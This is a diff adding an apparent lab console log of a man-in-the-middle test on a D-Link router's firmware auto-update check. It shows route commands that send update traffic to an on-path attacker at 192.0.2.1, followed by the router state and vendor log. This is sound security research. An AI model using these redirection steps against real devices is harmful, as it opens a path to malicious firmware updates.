@@ -1,0 +1,82 @@
+##### 001_mitm  2026-12-29T02:03:48+0800  rc=0  (18.2s)
+lab> H=/lab/busybox
+lab> T="$H timeout"
+lab> D() { printf '%s\n' "$*" > /tmp/dmsc.s; $T 40 dmsc -s /tmp/dmsc.s </dev/null 2>&1; echo "dmsc rc=$?"; }
+lab> L() { logread | $H grep -a -v -E 'SIGSEGV|epc =|ra  =|do_page_fault'; }
+lab> echo "== factory state: auto-update service and server =="
+lab> D "get Device.Services.Autoupdate."
+lab> echo "== step 1: name resolution of the update server on the router (vendor dnsmasq) =="
+lab> $H nslookup fwupdate.dlink.ru 2>&1 | $H grep -a -E 'Name|Address'
+lab> echo "== step 2: on-path attacker at 192.0.2.1:80. Only lab routes are added (main table and the vendor daemon's group_1/dhcp_1 tables); no device setting and no vendor file is changed. =="
+lab> $H ip route replace 192.0.2.1/32 via 192.168.0.2 dev br0
+lab> $H ip route add 192.0.2.1/32 via 192.168.0.2 dev br0 table group_1 2>&1
+lab> $H ip route add 192.0.2.1/32 via 192.168.0.2 dev br0 table dhcp_1 2>&1
+lab> $H ip route show table group_1
+lab> echo "== step 3: the router performs its update check against its configured server (the wizard sets exactly this parameter) =="
+lab> D "set Device.Services.Autoupdate.Check.=true"
+lab> sleep 12
+lab> echo "== step 4: router state after the check (every value is taken from the attacker's answers) =="
+lab> D "get Device.Services.Autoupdate."
+lab> echo "== vendor log =="
+lab> L | $H tail -14
+== factory state: auto-update service and server ==
+ChangeLog.max_instance = 0
+Check                  = false
+Enable                 = true
+FirmwareMD5            = ''
+FirmwareStatus         = 'Idle'
+FirmwareURL            = ''
+FirmwareVersion        = ''
+Period                 = 43200
+Server.max_instance    = 1
+Server.order           = ["1"]
+Server.1.Address       = 'fwupdate.dlink.ru'
+Server.1.index         = 0
+Status                 = 'Disabled'
+dmsc rc=0
+== step 1: name resolution of the update server on the router (vendor dnsmasq) ==
+Address:	127.0.0.1:53
+Name:	fwupdate.dlink.ru
+Address: 192.0.2.1
+== step 2: on-path attacker at 192.0.2.1:80. Only lab routes are added (main table and the vendor daemon's group_1/dhcp_1 tables); no device setting and no vendor file is changed. ==
+unreachable default  metric -1 
+192.0.2.1 via 192.168.0.2 dev br0 
+192.168.0.0/24 dev br0 scope link  src 192.168.0.1 
+224.0.0.251 dev br0 
+224.0.0.252 dev br0 
+== step 3: the router performs its update check against its configured server (the wizard sets exactly this parameter) ==
+key = Device.Services.Autoupdate.Check., value = true
+Status: OK
+dmsc rc=0
+dmsc rc=0
+== step 4: router state after the check (every value is taken from the attacker's answers) ==
+ChangeLog.max_instance = 0
+Check                  = false
+Enable                 = true
+FirmwareMD5            = ''
+FirmwareStatus         = 'NotSupported'
+FirmwareURL            = ''
+FirmwareVersion        = ''
+Period                 = 43200
+Server.max_instance    = 1
+Server.order           = ["1"]
+Server.1.Address       = 'fwupdate.dlink.ru'
+Server.1.index         = 0
+Status                 = 'Enabled'
+dmsc rc=0
+== vendor log ==
+#00296 Jun 19 16:06:23 [WARN] update_dhcp[690]: Start failed: Interface [Device.Network.Interface.Bridge.2.] is NULL or Not Enabled [StopOnFail: 1]
+#00297 Jun 19 16:06:24 [WARN] streams_condition[690]: Not active interface -> don't started IGMPX
+#00298 Jun 19 16:06:25 [WARN] search_ip_address[697]: IPv6 address is not found by interface [Device.Network.Interface.Bridge.1.] with ip range [::2 - ::64].
+#00299 Jun 19 16:06:25 [WARN] dnsmasq[725]: no servers found in /tmp/dnsmasq/resolv22.conf, will retry
+#00300 Jun 19 16:06:26 [INFO] anweb[722]: Starting...
+#00301 Jun 19 16:06:26 [WARN] streams_condition[697]: Not active interface -> don't started IGMPX
+#00302 Jun 19 16:06:27 [WARN] d_modules_get_ippfx_by_iface[697]: No valid IP address found.
+#00303 Jun 19 16:06:28 [WARN] d_modules_get_ippfx_by_iface[697]: No valid IP address found.
+#00304 Jun 19 16:06:28 [WARN] d_modules_resolv_hostname[697]: invalid listen_ip=(null);
+#00305 Jun 19 16:06:29 [INFO] anweb[753]: HTTP main server started on 80 port (ports).
+#00306 Jun 19 16:06:29 [INFO] anweb[753]: HTTP intercept server started on 81 port (ports).
+#00307 Jun 19 16:06:29 [INFO] anweb[753]: SafeDNS intercept server started on 5353,5454s port (ports).
+#00308 Jun 19 16:06:31 [INFO] init[103]: Boot time (phase 2): 5.79 sec (kernel), 31.36 (user)
+#00309 Jun 19 16:06:44 [NOTE] AUTOUPDATE[842]: This device DIR_1260_MT7621D_NON4RU is not supported
+@@RC=0@@
